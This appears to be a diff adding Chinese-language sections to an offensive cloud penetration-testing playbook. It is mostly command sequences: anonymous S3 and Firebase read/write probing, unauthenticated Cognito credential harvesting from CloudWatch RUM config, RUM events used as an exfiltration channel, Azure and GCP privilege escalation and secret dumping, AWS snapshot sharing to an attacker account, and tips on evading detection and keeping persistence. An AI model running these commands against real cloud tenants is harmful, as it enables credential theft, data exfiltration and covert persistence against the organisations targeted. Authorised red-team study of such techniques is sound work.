@@ -11,6 +11,8 @@ absorbed:
   - cloud-metadata-harvesting / aws-iam-privesc / aliyun-pentesting / cloud-aksk-exploit / cloud-iam-deep
   - aws-iam-privesc 的 Top 10 高频提权路径
   - 云侧持久化（新建密钥 / 新建账号 / 改信任策略 / 改函数代码）
+  - hunt-cloud-misconfig
+  - offensive-cloud
 version: 1.0.0
 ---
 
@@ -140,6 +142,88 @@ aws ssm list-command-invocations --command-id <CMD_ID> --details
 # 有 ec2:GetPasswordData + 对应密钥对私钥 → 解密 Windows 初始口令
 aws ec2 get-password-data --instance-id <TARGET> --priv-launch-key key.pem
 ```
+### 补充：hunt-cloud-misconfig 的可执行细节
+
+**匿名桶与 Firebase（不碰目标主机，只碰公开面）**
+
+```bash
+aws s3 ls s3://<bucket> --no-sign-request
+for n in <TARGET> <TARGET>-backup <TARGET>-assets <TARGET>-prod <TARGET>-staging; do
+  printf '%-24s ' "$n"; curl -s -o /dev/null -w '%{http_code}\n' "https://$n.s3.amazonaws.com/"
+done
+curl -s "https://<TARGET>.firebaseio.com/.json"                                  # 读
+curl -s -X PUT "https://<TARGET>.firebaseio.com/probe.json" -d '"tgs-marker"'   # 写（只写一个唯一 marker）
+```
+
+**CloudWatch RUM → 匿名 Cognito 凭据（2024–2026 新面，前端就能读到入口）**
+
+```bash
+grep -REn "cwr\(['\"]init['\"]|from\s+['\"]aws-rum-web['\"]|new\s+AwsRum\(" .
+grep -ErohE "identityPoolId['\"]?\s*[:=]\s*['\"]([a-z]{2}-[a-z]+-[0-9]+:[0-9a-f-]{36})['\"]" .
+grep -ErohE "guestRoleArn['\"]?\s*[:=]\s*['\"]arn:aws:iam::[0-9]{12}:role/[A-Za-z0-9._/-]+['\"]" .
+grep -ErohE "dataplane\.rum\.[a-z0-9-]+\.amazonaws\.com" .
+# 拿到 identityPoolId 之后，任何人不用认证就能换 STS：
+aws cognito-identity get-id --identity-pool-id "us-east-1:<POOL_UUID>" --region us-east-1 --no-sign-request
+aws cognito-identity get-credentials-for-identity --identity-id "us-east-1:<RETURNED_UUID>" --region us-east-1 --no-sign-request
+aws sts get-caller-identity && enumerate-iam --access-key <AK> --secret-key <SK>
+```
+
+- 严重度分档：`guestRoleArn` 通配（`*:*` 或多服务） = Critical（匿名全 AWS 面）；含 `cognito-identity:*` 或 `iam:PassRole` = High（提权原语）；只有 `rum:PutRumEvents` 且资源级限定 = informational（本来就是这么配的）。
+- 同一套 `put-rum-events` 还能当**外带通道**（无需 S3 写权限）：`--user-details '{"userId":"<base64 数据>"}'` 或 `type: com.amazon.rum.custom_event` 的 `details` 字段。
+- 自托管 `cwr.js` 落在可接管子域 = 9.8：全客户页面的持久脚本，见 `asset-family-expansion` 的接管判据。
+
+**本地复现云链（不碰真云，先把提权脚本跑通）**
+
+```bash
+docker run -d --name lab-localstack -p 14566:4566 localstack/localstack:3.0   # 4.x 需 Pro，钉 3.0
+export AWS_REQUEST_CHECKSUM_CALCULATION=when_required AWS_RESPONSE_CHECKSUM_VALIDATION=when_required
+export AWS_ENDPOINT_URL=http://localhost:14566 AWS_ACCESS_KEY_ID=test AWS_SECRET_ACCESS_KEY=test AWS_DEFAULT_REGION=us-east-1
+```
+
+少了上面两个 checksum 变量，awscli ≥2.30 打 LocalStack 3.0 会报 `InvalidRequest`（`aws s3 cp/sync` 全失败）。
+
+**判据（别把 recon 当洞）**：公开桶里只有静态资源/公共 app config = informational，要 PII/密钥/源码/客户数据才算；`169.254.169.254` 从**外部**能访问是另一类问题，SSRF 才是打元数据的桥（转 `inject/ssrf`）；「可写桶」必须写唯一 marker 并从干净会话读回。
+
+### 补充：offensive-cloud 的可执行细节
+
+**Azure（拿到 Entra 账号之后的主线）**
+
+```bash
+az account show; az ad signed-in-user show
+az role assignment list --all --assignee $(az ad signed-in-user show --query id -o tsv)
+az rest --method GET --uri "https://graph.microsoft.com/v1.0/me"
+curl -s -H "Metadata:true" "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
+# 提权：App Registration 的 owner → 给自己加 secret/cert → 铸 app-only token（拿应用的全部权限）
+az ad app credential reset --id <APP_ID> --append
+# 数据面三把钥匙
+az storage account keys list -g <RG> -n <SA>; az keyvault secret show --vault-name <KV> -n <NAME>
+az cosmosdb keys list -g <RG> -n <ACCT>; az sql server ad-admin create -g <RG> -s <SRV> -u <ME> -i <OBJ_ID>
+roadrecon auth -u <USER> -p <PASS> && roadrecon gather && roadrecon gui
+azurehound list -u <USER> -p <PASS> --tenant <TENANT>.onmicrosoft.com
+```
+
+- Azure 的高价值角色集中在两个：**App Registration owner**（加凭据 = 应用权限全给）与 **Privileged Authentication Administrator**（可重置 Global Admin 的 MFA/口令）；Conditional Access 里把自己加的 service principal 塞进 trusted locations/exclusions 是常见持久化。
+
+**GCP（actAs 是主链）**
+
+```bash
+gcloud auth list; gcloud projects list; gcloud projects get-iam-policy $(gcloud config get-value project)
+gcloud iam service-accounts get-iam-policy <SA_EMAIL>        # 找 ServiceAccountTokenCreator / serviceAccountUser
+python gcp_scanner.py -k gcp.json -o out/                    # 全量枚举
+gcloud storage ls; gsutil iam get gs://<BUCKET>
+gcloud secrets versions access latest --secret=<NAME>
+gcloud organizations list; gcloud resource-manager folders list --organization <ID>
+gcloud projects list --filter="parent.id=<FOLDER_ID>"        # 从 folder 往兄弟项目横移
+```
+
+- 两条经典链：`iam.serviceAccountUser` + `compute.instances.create`（把 SA 挂到新 VM，从 IMDS 取该 SA 的 token）；`cloudfunctions.functions.create` + actAs（函数里以目标 SA 身份跑）。
+
+**AWS 补三条本卡没写的**：`iam:CreateLoginProfile` 给「尚无控制台密码」的用户设密码 → 直接进控制台；跨账号信任检索 `aws iam list-roles --query 'Roles[?AssumeRolePolicyDocument!=null]'` 再 grep 自己账号，有 Organizations 权限就 `aws organizations list-accounts` 走组织面；**快照外带**（绕过主机层护栏）`aws ec2 modify-snapshot-attribute --snapshot-id <SNAP> --attribute createVolumePermission --create-volume-permission "Add=[{UserId=<MY_ACCT>}]"`、RDS 用 `modify-db-snapshot-attribute --attribute-name restore --values-to-add <MY_ACCT>`，再挂到自己账号离线读。参数仓库常直接给明文：`aws ssm get-parameters-by-path --path / --recursive --with-decryption`。
+
+**CI/CD OIDC 是最高性价比的横向**：信任策略里 `"token.actions.githubusercontent.com:sub": "repo:org/*"` 这种通配 = 该组织任意仓库（含攻击者能开 PR 的 fork/新仓库）都能 assume，直接换云凭据。
+
+**检测盲点（写报告时说明为什么没被发现）**：VPC Flow Logs 只收 IP 流量，控制面 API 调用只有 CloudTrail 记；EventBridge 规则触发自有 Lambda、以及把 AWS Config 的 delivery channel 改指向自己的桶，都是低噪声持久化面。
+
 ## 四、升级路径
 | 拿到什么 | 下一步 | 交给谁 |
 |---|---|---|
